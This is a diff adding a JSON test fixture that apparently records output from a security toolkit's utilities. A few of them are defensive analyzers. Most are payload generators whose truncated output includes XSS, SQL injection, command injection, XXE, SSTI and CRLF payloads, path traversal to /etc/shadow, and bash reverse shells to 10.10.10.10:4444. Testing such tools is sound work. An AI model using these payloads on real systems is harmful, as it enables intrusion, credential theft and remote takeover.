+  {
+    "id": "email-header-analyzer",
+    "status": "executed",
+    "output": "{\n  \"from\": [\n    \"alice@example.com\"\n  ],\n  \"replyTo\": [],\n  \"returnPath\": [],\n  \"subject\": [\n    \"Test\"\n  ],\n  \"received\": [],\n  \"reportedAuthentication\": [],\n  \"indicators\": [\n    {\n      \"type\": \"email\",\n      \"value\": \"alice@example.com\",\n      \"count\": 1,\n      \"locations\": [\n        {\n          \"offset\": 6,\n          \"line\": 1\n        }\n      ]\n    },\n    {\n      \"type\": \"domain\",\n      \"va"
+  },
+  {
+    "id": "har-inspector",
+    "status": "executed",
+    "output": "{\n  \"format\": \"KeySec redacted HAR summary v1\",\n  \"limitations\": \"Not a HAR replacement. Bodies, header values, cookies, URL paths, user info and query values are excluded. Hostnames may still be sensitive.\",\n  \"requests\": [\n    {\n      \"index\": 0,\n      \"origin\": \"https://example.com\",\n      \"method\": \"GET\",\n      \"status\": 200,\n      \"durationMs\": 12,\n      \"queryCount\": 0,\n      \"hasRequestBody"
+  },
+  {
+    "id": "sigma-structure-check",
+    "status": "executed",
+    "output": "{\n  \"structuralChecksPassed\": true,\n  \"errors\": [],\n  \"title\": \"Test\",\n  \"logsource\": {\n    \"product\": \"windows\"\n  },\n  \"selectors\": [\n    \"selection\"\n  ],\n  \"condition\": \"selection\",\n  \"limitation\": \"Structural assistance only. Conditions, modifiers, correlations and backend mappings are not compiled or executed. This is not full Sigma conformance validation.\"\n}"
+  },
+  {
+    "id": "file-triage",
+    "status": "executed",
+    "output": "{\n  \"name\": \"fixture.png\",\n  \"size\": 68,\n  \"sha256\": \"dea884ad8de840cab494dc165734f6e03916a57d36a2eeff6f3e625cfe0f534a\",\n  \"signature\": {\n    \"type\": \"PNG\",\n    \"description\": \"PNG image\",\n    \"confidence\": \"High\"\n  },\n  \"entropyBitsPerByte\": 4.414691651799149,\n  \"strings\": [],\n  \"limitation\": \"Descriptive file triage, not a malware verdict. Strings are sampled from the first 1 MB and limited to 2"
+  },
+  {
+    "id": "xss-payload-generator",
+    "status": "executed",
+    "output": "XSS Payload Generator\n\n---\nBasic Payloads\n\n---\n1. <script>alert(1)</script>\n2. <img src=x onerror=\"alert(1)\">\n3. <svg onload=\"alert(1)\">\n4. <body onload=\"alert(1)\">\n5. <iframe src=\"javascript:alert(1)\">\n6. <object data=\"javascript:alert(1)\">\n7. <embed src=\"javascript:alert(1)\">\n8. <math><maction actiontype=\"statusline#alert(1)\">\n9. <input type=\"image\" src=x onerror=\"alert(1)\">\n10. <video src=x one"
+  },
+  {
+    "id": "sqli-cheatsheet",
+    "status": "executed",
+    "output": "SQL Injection Cheatsheet\nDatabase: GENERIC\nCategory: auth-bypass\n\n---\nGeneric Payloads\n\n---\n1. ' OR '1'='1\n2. ' OR '1'='1'--\n3. ' OR '1'='1'/*\n4. admin'--\n5. ' OR 1=1--\n6. ') OR ('1'='1\n7. ' OR ''='\n8. 1' OR '1'='1\n\n---\nGENERIC-Specific\n\n---\n1. ' OR '1'='1\n2. ' OR '1'='1'--\n3. ' OR '1'='1'/*\n4. admin'--\n5. ' OR 1=1--\n6. ') OR ('1'='1\n7. ' OR ''='\n8. 1' OR '1'='1\n"
+  },
+  {
+    "id": "reverse-shell-generator",
+    "status": "executed",
+    "output": "Reverse Shell Generator\nTarget: 10.10.10.10:4444\nListener command: nc -lvnp 4444\n\n---\nBASH\n\n---\n1. bash -i >& /dev/tcp/10.10.10.10/4444 0>&1\n\n2. bash -c 'bash -i >& /dev/tcp/10.10.10.10/4444 0>&1'\n\n3. /bin/bash -i > /dev/tcp/10.10.10.10/4444 0<&1 2>&1\n\n4. 0<&196;exec 196<>/dev/tcp/10.10.10.10/4444; sh <&196 >&196 2>&196\n\n5. exec 5<>/dev/tcp/10.10.10.10/4444;cat <&5|while read line;do $line 2>&5 >&"
+  },
+  {
+    "id": "ssrf-url-generator",
+    "status": "executed",
+    "output": "SSRF URL Generator\n\n---\nLocalhost Bypasses\n\n---\nhttp://127.0.0.1\nhttp://localhost\nhttp://127.1\nhttp://0.0.0.0\nhttp://0\nhttp://[::1]\nhttp://[0:0:0:0:0:0:0:1]\nhttp://localhost.localdomain\nhttp://127.0.0.1.nip.io\nhttp://127.0.0.1.xip.io\nhttp://2130706433\nhttp://0x7f000001\nhttp://017700000001\nhttp://127.0.1\nhttp://127.1.1.1\n"
+  },
+  {
+    "id": "unicode-confusables",
+    "status": "executed",
+    "output": "Unicode Confusables\nOriginal: Hello world\n\n---\nLookalike Variants\n\n---\n1. ḥêӏļo ŵorłԁ\n2. hęḷlò ẉøṛӏԁ\n3. һeḷlô worļd\n4. ḥêӏӏo woŕlɗ\n5. heӏӏò ŵoгld\n\nCharacter Mappings\n'h' → һ ḥ ĥ\n'e' → е ẹ ė ę ë\n'l' → ӏ ḷ ł ļ\n'o' → о ο ọ ö ò\n'w' → ԝ ẉ ŵ\n'r' → г ṛ ŕ\n'd' → ԁ ḍ ɗ\n"
+  },
+  {
+    "id": "command-injection-cheatsheet",
+    "status": "executed",
+    "output": "Command Injection Cheatsheet\n\n---\nLinux Payloads (command: id)\n\n---\n1. ; id\n2. | id\n3. || id\n4. & id\n5. && id\n6. `id`\n7. $(id)\n8. \nid\n9. %0aid\n10. %0d%0aid\n11. {id,}\n12. $((id))\n\n\nCommon bypass techniques:\n• Use URL encoding: %26 instead of &\n• Use whitespace alternatives: ${IFS}, $IFS, {,}\n• Use quotes: \"c\"a\"t\" instead of cat\n• Use wildcards: /b?n/c?t instead of /bin/cat"
+  },
+  {
+    "id": "lfi-path-traversal",
+    "status": "executed",
+    "output": "LFI/Path Traversal Cheatsheet\n\n---\nLinux Target Files\n\n---\n../../../../..//etc/passwd\n../../../../..//etc/shadow\n../../../../..//etc/group\n../../../../..//etc/hosts\n../../../../..//etc/hostname\n../../../../..//etc/issue\n../../../../..//etc/motd\n../../../../..//etc/mysql/my.cnf\n../../../../..//etc/apache2/apache2.conf\n../../../../..//etc/nginx/nginx.conf\n... and more system files\n\n---\nURL Encoding\n"
+  },
+  {
+    "id": "xxe-payload-generator",
+    "status": "executed",
+    "output": "XXE Payload Generator\n\n---\nClassic XXE (File Read)\n\n---\n<?xml version=\"1.0\"?>\n<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]>\n<foo>&xxe;</foo>\n\n<?xml version=\"1.0\"?>\n<!DOCTYPE foo [<!ELEMENT foo ANY>\n<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]>\n<foo>&xxe;</foo>\n\n\n---\nPHP Wrappers\n\n---\n<!ENTITY xxe SYSTEM \"php://filter/read=convert.base64-encode/resource=/etc/passwd\">\n<!ENTITY xxe SYSTEM "
+  },
+  {
+    "id": "ssti-payload-generator",
+    "status": "executed",
+    "output": "SSTI Payload Generator\nDetection: {{7*7}} or ${7*7} → should return 49\n\n---\nJINJA2\n\n---\n1. {{7*7}}\n2. {{7*'7'}}\n3. {{config}}\n4. {{config.items()}}\n5. {{self.__dict__}}\n6. {{request.environ}}\n7. {{request.application.__globals__}}\n8. {{''.__class__}}\n9. {{''.__class__.__mro__}}\n10. {{''.__class__.__mro__[1].__subclasses__()}}\n11. {{''.__class__.__base__.__subclasses__()}}\n12. {{request.application"
+  },
+  {
+    "id": "open-redirect-cheatsheet",
+    "status": "executed",
+    "output": "Open Redirect Cheatsheet\n\n---\nBypass Payloads\n\n---\n//evil.com\n\\/\\/evil.com\n/\\evil.com\n//evil.com/%2f..\nhttps:evil.com\nhttp://legit.com@evil.com\nhttp://evil.com#legit.com\nhttp://evil.com?legit.com\n%68%74%74%70%73%3a%2f%2fevil.com\n\nTest with: ?url=, ?redirect=, ?next=, ?return=\n"
+  },
+  {
+    "id": "crlf-injection-cheatsheet",
+    "status": "executed",
+    "output": "CRLF Injection Cheatsheet\n\n---\nBasic CRLF Payloads\n\n---\n%0d%0a\n%0a\n%0d\n%0d%0a%0d%0a\n%0d%0a%09\n\\r\\n\n\\r\n\\n\n\n\n---\nHeader Injection\n\n---\n%0d%0aSet-Cookie:crlf=injection\n%0d%0aSet-Cookie:session=attacker%0d%0a\n%0d%0aX-Injected-Header:value\n%0d%0aLocation:https://evil.com\n%0d%0aContent-Type:text/html\n%0d%0aContent-Length:0\n%0d%0aX-XSS-Protection:0\n%0d%0aAccess-Control-Allow-Origin:*\n\n\n---\nResponse Split"
+  },
+  {
+    "id": "idor-cheatsheet",
+    "status": "executed",
+    "output": "IDOR/Broken Access Control Cheatsheet\n\n---\nNumeric ID Manipulation\n\n---\n/api/user/123 → /api/user/124 (increment)\n/api/user/123 → /api/user/122 (decrement)\n/api/user/123 → /api/user/1 (first user)\n/api/user/123 → /api/user/0 (zero)\n/api/user/123 → /api/user/-1 (negative)\n/api/user/123 → /api/user/999999 (high number)\n/api/user/123 → /api/user/00123 (zero-padded)\n/api/user/123 → /api/user/123.0 (fl"
+  }
+]
